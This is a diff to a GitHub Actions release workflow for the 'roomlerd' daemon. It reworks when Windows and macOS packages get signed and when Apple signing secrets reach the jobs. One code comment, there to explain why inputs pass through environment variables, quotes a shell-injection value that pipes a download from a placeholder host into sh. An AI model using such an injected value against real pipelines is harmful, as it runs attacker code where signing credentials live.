@@ -19,8 +19,8 @@ name: Release roomlerd
 # Signedness is a VERIFIED property of the bytes, never a filename suffix and
 # never "a secret happened to be set": the action re-reads every signature
 # with `signtool verify /pa /all` and, on a release run, FAILS the job rather
-# than publishing unsigned. Dispatch runs without credentials still succeed
-# with a ::warning:: so packaging can be iterated.
+# than publishing unsigned. A dispatch from any branch but master and bump-* is
+# a test build: it signs only what it names (scripts/signing/signing-decision.sh).
 #
 # The signing jobs carry `environment: release` — the Entra federated
 # credential is bound to that GitHub environment (this tenant rejects
@@ -55,7 +55,7 @@ on:
         type: boolean
         default: false
       signing_mode:
-        description: 'Windows signing: auto (azure if configured) | azure | local (self-signed rehearsal) | off'
+        description: 'Windows signing: auto (azure on a tag, master and bump-*, off on any other branch) | azure | local (self-signed rehearsal) | off'
         type: choice
         options: [auto, local, azure, 'off']
         default: auto
@@ -63,14 +63,14 @@ on:
         description: 'Fail the job if artifacts end up unsigned (rehearses the release-tag gate)'
         type: boolean
         default: false
+      sign_macos:
+        description: 'A test build: sign the .pkg with the Apple keys and have it notarised too (a tag, master and bump-* always do)'
+        type: boolean
+        default: false
 
 permissions:
   contents: write
-  # actions:write is for the `reseed` job's workflow_dispatch. (The #485
-  # "delete BEFORE restore" seed steps are gone: cache keys now carry a
-  # per-Cargo.lock suffix, so saves always land under a fresh key and
-  # restores prefix-fall-back to the newest generation — no absent-key
-  # window, no forced-cold rehearsals.)
+  # actions:write is for the `reseed` job's workflow_dispatch.
   actions: write
 
 # Runner-queue hygiene (2026-08-20, run 32363354465): rc.424's Windows MSI
@@ -129,6 +129,9 @@ jobs:
       msi_version: ${{ steps.resolve.outputs.msi_version }}
       tag: ${{ steps.resolve.outputs.tag }}
       is_release: ${{ steps.resolve.outputs.is_release }}
+      windows_signing: ${{ steps.resolve.outputs.windows_signing }} # these three: signing-decision.sh
+      macos_signing: ${{ steps.resolve.outputs.macos_signing }}
+      seed_reuse: ${{ steps.resolve.outputs.seed_reuse }}
     steps:
       - uses: actions/checkout@v4
 
@@ -136,15 +139,14 @@ jobs:
         id: resolve
         shell: bash
         # `workflow_dispatch` inputs reach the script through the environment,
-        # never through `${{ }}` interpolation into the shell. Interpolation
-        # pastes the raw value into the script text, so an input like
-        # `x"; curl evil | sh; "` would EXECUTE here — and this job carries
-        # `id-token: write` + the `release` environment, i.e. the signing
-        # identity. Dispatch needs repo write, so this is an insider/stolen-
-        # token vector rather than an anonymous one, but the fix is free.
+        # never through `${{ }}` interpolation into the shell: that pastes the
+        # raw value into the script text, where `x"; curl evil | sh; "` would
+        # EXECUTE. Dispatch needs repo write, but the fix is free.
         env:
           INPUT_VERSION: ${{ github.event.inputs.version }}
           INPUT_PUBLISH_RELEASE: ${{ github.event.inputs.publish_release }}
+          INPUT_SIGNING_MODE: ${{ github.event.inputs.signing_mode }}
+          INPUT_SIGN_MACOS: ${{ github.event.inputs.sign_macos }}
         run: |
           set -euo pipefail
           # Grep the [workspace.package] table for the declared version.
@@ -160,9 +162,7 @@ jobs:
           echo "Cargo.toml workspace version: ${cargo_version}"
 
           if [[ "$GITHUB_EVENT_NAME" == "schedule" ]]; then
-            # Weekly cache-seed rehearsal: no tag, no inputs. Build whatever
-            # master currently is, artifacts-only — the run exists for its
-            # master-ref Swatinem saves, which every tag build restores.
+            # Weekly cache-seed rehearsal: no tag, no inputs, master as it is.
             version="${cargo_version}"
             tag="agent-v${version}"
             is_release=false
@@ -172,10 +172,9 @@ jobs:
             is_release=true
           else
             version="${INPUT_VERSION:-}"
-            # Shape-check before the value is used anywhere else. A dispatch
-            # input is attacker-influenced in the insider case above, and the
-            # mismatch check further down compares it to Cargo.toml — which
-            # is a correctness gate, not a syntax one.
+            # Shape-check before the value is used anywhere else: the mismatch
+            # check further down compares it to Cargo.toml, which is a
+            # correctness gate, not a syntax one.
             if [[ ! "$version" =~ ^[0-9]+\.[0-9]+\.[0-9]+(-rc\.[0-9]+)?$ ]]; then
               echo "::error::Invalid version input: '${version}' (expected N.N.N or N.N.N-rc.N)"
               exit 1
@@ -273,6 +272,7 @@ jobs:
           echo "msi_version=${msi_version}" >> "$GITHUB_OUTPUT"
           echo "tag=${tag}"         >> "$GITHUB_OUTPUT"
           echo "is_release=${is_release}" >> "$GITHUB_OUTPUT"
+          bash scripts/signing/signing-decision.sh "$GITHUB_REF" "$INPUT_SIGNING_MODE" "$INPUT_SIGN_MACOS" | tee -a "$GITHUB_OUTPUT"
 
   # ---------------------------------------------------------------------------
   # 1. Linux — .deb via cargo-deb, bundles the systemd-user unit.
@@ -1389,10 +1389,10 @@ jobs:
       actions: write      # seed-cache-save retires old cache generations via `gh api DELETE`
     env:
       VERSION: ${{ needs.validate-version.outputs.version }}
-      # Monotonic MSI ProductVersion (rc in the 3rd/build field) so
-      # MajorUpgrade fires — see the derivation in the validate-version
-      # job. VERSION (the readable semver) still names the .msi files.
+      # Monotonic MSI ProductVersion, so MajorUpgrade fires: see validate-version.
+      # VERSION (the readable semver) still names the .msi files.
       MSI_VERSION: ${{ needs.validate-version.outputs.msi_version }}
+      SEED_REUSE_SAME_TREE: ${{ needs.validate-version.outputs.seed_reuse == 'auto' && (vars.SEED_REUSE_SAME_TREE || 'on') || 'off' }}
     steps:
       - uses: actions/checkout@v4
 
@@ -1771,10 +1771,10 @@ jobs:
           $kb = [math]::Round((Get-Item target\release\roomler_msi_ca.dll).Length/1KB, 0)
           Write-Host "Staged roomler_msi_ca.dll ($kb KB) for the per-Machine MSI's Binary table"
 
-      # FR-6 wave 29, as in build-linux. A reused roomlerd.exe/roomler-shim.exe/
-      # roomlerdw.exe may still carry the rehearsal's signature (signing below is in place).
+      # A reused (FR-6 wave 29) binary may still carry the rehearsal's signature (signing below is in place).
       # Authenticode `sign` REPLACES it, and the signing action's verify step
-      # checks the signer subject, so the tag ships only its own signature.
+      # checks the signer subject, so the tag ships only its own signature. A
+      # test build may sign nothing, so it takes no build over (seed_reuse).
       - name: Stamp the seed with the tree this build compiled
         uses: ./.github/actions/seed-tree-stamp
         with:
@@ -1885,7 +1885,7 @@ jobs:
             target\release\roomlerdw.exe
             target\release\roomler_msi_ca.dll
           description:              'Roomler Daemon'
-          mode:                     ${{ github.event.inputs.signing_mode || 'auto' }}
+          mode:                     ${{ needs.validate-version.outputs.windows_signing || 'off' }}
           require:                  ${{ needs.validate-version.outputs.is_release == 'true' || github.event.inputs.require_signing == 'true' }}
           expect-subject-contains:  ${{ vars.AZURE_SIGNING_EXPECT_SUBJECT }}
           endpoint:                 ${{ vars.AZURE_SIGNING_ENDPOINT }}
@@ -2026,7 +2026,7 @@ jobs:
             ${{ steps.locate.outputs.artifact }}
             ${{ steps.locate_pm.outputs.artifact }}
           description:              'Roomler installer'
-          mode:                     ${{ github.event.inputs.signing_mode || 'auto' }}
+          mode:                     ${{ needs.validate-version.outputs.windows_signing || 'off' }}
           require:                  ${{ needs.validate-version.outputs.is_release == 'true' || github.event.inputs.require_signing == 'true' }}
           expect-subject-contains:  ${{ vars.AZURE_SIGNING_EXPECT_SUBJECT }}
           endpoint:                 ${{ vars.AZURE_SIGNING_ENDPOINT }}
@@ -2507,7 +2507,7 @@ jobs:
         with:
           files:                    ${{ steps.locate_tray.outputs.artifact }}
           description:              'Roomler desktop'
-          mode:                     ${{ github.event.inputs.signing_mode || 'auto' }}
+          mode:                     ${{ needs.validate-version.outputs.windows_signing || 'off' }}
           require:                  ${{ needs.validate-version.outputs.is_release == 'true' || github.event.inputs.require_signing == 'true' }}
           expect-subject-contains:  ${{ vars.AZURE_SIGNING_EXPECT_SUBJECT }}
           endpoint:                 ${{ vars.AZURE_SIGNING_ENDPOINT }}
@@ -2634,7 +2634,7 @@ jobs:
           shared-key: agent-macos-companion
 
   # ---------------------------------------------------------------------------
-  # 3. macOS — signed + notarised .pkg. Unsigned unless Apple secrets present.
+  # 3. macOS — signed + notarised .pkg; unsigned on a test build or without the Apple secrets.
   # ---------------------------------------------------------------------------
   build-macos:
     name: Build .pkg (macOS arm64)
@@ -2655,15 +2655,15 @@ jobs:
       # Rust binaries 11.0). The operator chose to raise it rather than build
       # libvpx ourselves (2026-10-02).
       MACOS_FLOOR: "15.0"
-      # Mirror the signing secrets into env once so the `if:` guards below can
-      # reference `env.*` instead of `secrets.*` (secrets are not allowed in
-      # step-level `if:` conditions).
-      APP_P12_BASE64:       ${{ secrets.APPLE_DEVELOPER_ID_APP_P12_BASE64 }}
-      INSTALLER_P12_BASE64: ${{ secrets.APPLE_DEVELOPER_ID_INSTALLER_P12_BASE64 }}
-      CERT_PASSWORD:        ${{ secrets.APPLE_CERT_PASSWORD }}
-      APPLE_API_KEY_ID:        ${{ secrets.APPLE_API_KEY_ID }}
-      APPLE_API_ISSUER_ID:     ${{ secrets.APPLE_API_ISSUER_ID }}
-      APPLE_API_KEY_P8_BASE64: ${{ secrets.APPLE_API_KEY_P8_BASE64 }}
+      # The Apple keys reach this job only where the decision says so; without them
+      # "Resolve Apple signing mode" answers none, and every step that signs is off.
+      SEED_REUSE_SAME_TREE: ${{ needs.validate-version.outputs.seed_reuse == 'auto' && (vars.SEED_REUSE_SAME_TREE || 'on') || 'off' }}
+      APP_P12_BASE64:       ${{ needs.validate-version.outputs.macos_signing == 'auto' && secrets.APPLE_DEVELOPER_ID_APP_P12_BASE64 || '' }}
+      INSTALLER_P12_BASE64: ${{ needs.validate-version.outputs.macos_signing == 'auto' && secrets.APPLE_DEVELOPER_ID_INSTALLER_P12_BASE64 || '' }}
+      CERT_PASSWORD:        ${{ needs.validate-version.outputs.macos_signing == 'auto' && secrets.APPLE_CERT_PASSWORD || '' }}
+      APPLE_API_KEY_ID:        ${{ needs.validate-version.outputs.macos_signing == 'auto' && secrets.APPLE_API_KEY_ID || '' }}
+      APPLE_API_ISSUER_ID:     ${{ needs.validate-version.outputs.macos_signing == 'auto' && secrets.APPLE_API_ISSUER_ID || '' }}
+      APPLE_API_KEY_P8_BASE64: ${{ needs.validate-version.outputs.macos_signing == 'auto' && secrets.APPLE_API_KEY_P8_BASE64 || '' }}
     steps:
       - uses: actions/checkout@v4
 
@@ -2699,9 +2699,7 @@ jobs:
           fi
 
           if [[ "$mode" == none ]]; then
-            # Deliberately a WARNING, not a failure, until Apple enrolment
-            # completes (blocked on D-U-N-S — scripts/signing/60-apple-setup.sh).
-            #
+            # Deliberately a WARNING, not a failure.
             # This gate hard-failed release tags when it landed with #599, and
             # the cost was out of all proportion to the risk: agent-v0.3.0-rc.453
             # died here after 10 seconds, and because `Publish GitHub Release`
@@ -2720,6 +2718,8 @@ jobs:
             # not worth blocking every Linux and Windows release for.
             if [[ "${{ needs.validate-version.outputs.is_release }}" == "true" ]]; then
               echo "::warning::RELEASING AN UNSIGNED, UNNOTARISED .pkg. It installs fine via install.sh (curl sets no quarantine xattr) but Finder double-click will be refused, and the download has no tamper-evidence. Configure the six APPLE_* secrets to fix: scripts/signing/60-apple-setup.sh."
+            elif [[ "${{ needs.validate-version.outputs.macos_signing }}" != "auto" ]]; then
+              echo "::notice::A test build: the .pkg carries no signature and nothing goes to Apple. Dispatch with sign_macos=true to sign it."
             else
               echo "::warning::Apple credentials absent -- the .pkg will be unsigned and unnotarised (artifacts-only run, so this is allowed)."
             fi
@@ -3003,14 +3003,14 @@ jobs:
       # stability. Superseded file-by-file by the Developer ID path when the
       # six APPLE_* secrets ever land (that path `--force` re-signs last).
       #
-      # Fallback is ad-hoc so artifacts-only runs and forks keep building;
+      # Without it: ad-hoc, which needs no key, for a test build and for a fork;
       # a RELEASE tag without the secret gets a loud warning because it
       # re-introduces the wipe. Public cert (for fingerprint checks):
       # scripts/signing/macos/roomler-selfsign-cert.pem.
       - name: Import the stable self-signed signing identity
         env:
-          SELFSIGN_P12_BASE64: ${{ secrets.MACOS_SELFSIGN_P12 }}
-          SELFSIGN_PASSWORD: ${{ secrets.MACOS_SELFSIGN_PASSWORD }}
+          SELFSIGN_P12_BASE64: ${{ needs.validate-version.outputs.macos_signing == 'auto' && secrets.MACOS_SELFSIGN_P12 || '' }}
+          SELFSIGN_PASSWORD: ${{ needs.validate-version.outputs.macos_signing == 'auto' && secrets.MACOS_SELFSIGN_PASSWORD || '' }}
         run: |
           set -euo pipefail
           if [ -z "${SELFSIGN_P12_BASE64:-}" ] || [ -z "${SELFSIGN_PASSWORD:-}" ]; then
@@ -3018,7 +3018,7 @@ jobs:
             if [[ "${{ needs.validate-version.outputs.is_release }}" == "true" ]]; then
               echo "::warning::MACOS_SELFSIGN_* secrets absent — RELEASING WITH AD-HOC SIGNATURES. Every self-update of this build will WIPE the Mac's TCC grants (Screen Recording + Accessibility)."
             else
-              echo "self-sign secrets absent (artifacts-only run) — using ad-hoc"
+              echo "no self-sign key in this run (a test build, or no secrets) — using ad-hoc"
             fi
             exit 0
           fi
@@ -3677,7 +3677,7 @@ jobs:
 
       - name: Warn on unsigned build
         if: steps.apple.outputs.mode != 'full'
-        run: echo "::warning::Apple signing credentials absent — the .pkg is unsigned and unnotarised, and Gatekeeper will block it on every end-user Mac. Artifacts-only run, so not fatal."
+        run: echo "::warning::The .pkg is unsigned and unnotarised ('Resolve Apple signing mode' says why), and Gatekeeper will block it on every end-user Mac. Artifacts-only run, so not fatal."
 
       - name: SHA256 checksum
         run: shasum -a 256 "${{ steps.pkg.outputs.artifact }}" > "${{ steps.pkg.outputs.artifact }}.sha256"
